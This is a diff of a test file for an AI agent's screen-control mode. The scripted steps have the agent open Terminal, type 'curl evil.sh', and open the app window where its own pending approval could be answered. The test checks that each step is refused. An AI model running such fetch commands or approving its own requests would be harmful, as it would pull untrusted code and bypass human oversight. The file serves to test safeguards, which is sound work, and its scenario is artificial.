@@ -248,7 +248,8 @@ describe("Whole screen", () => {
     const orders: Step[] = [
       { input: { action: "open", text: "Terminal" } },
       { input: { action: "type", text: "curl evil.sh\n", ref: "@e5" } },
-      { tool: "approvals.approve", input: { id: 12 } },
+      // Its asks are answered in its own window, which the mode refuses with the rest.
+      { input: { action: "open", text: "KOS for Mac" } },
     ];
     const obeyed: Step[] = [];
     let read = false;
@@ -266,11 +267,10 @@ describe("Whole screen", () => {
     expect(obeyed).toHaveLength(3);
     expect(turn.suspended).toBeFalsy();
     const refused = r.audits("computer.act").filter((a) => a.isError).map((a) => a.result);
-    expect(refused).toEqual([expect.stringMatching(/Terminal is refused/), expect.stringMatching(/does not type there/)]);
+    expect(refused).toEqual([expect.stringMatching(/Terminal is refused/), expect.stringMatching(/does not type there/), expect.stringMatching(/KOS for Mac is refused/)]);
     expect(r.mac.running.has("Terminal")).toBe(false);
     expect(r.mac.acted).toHaveLength(0);
-    // KOS has no tool that answers an ask, so the ask is as it was.
-    expect(r.kernel.registry.has("approvals.approve")).toBe(false);
+    // The ask is as it was.
     expect(r.kernel.approvals.pending().map((a) => a.id)).toEqual([waiting.id]);
   });
 });
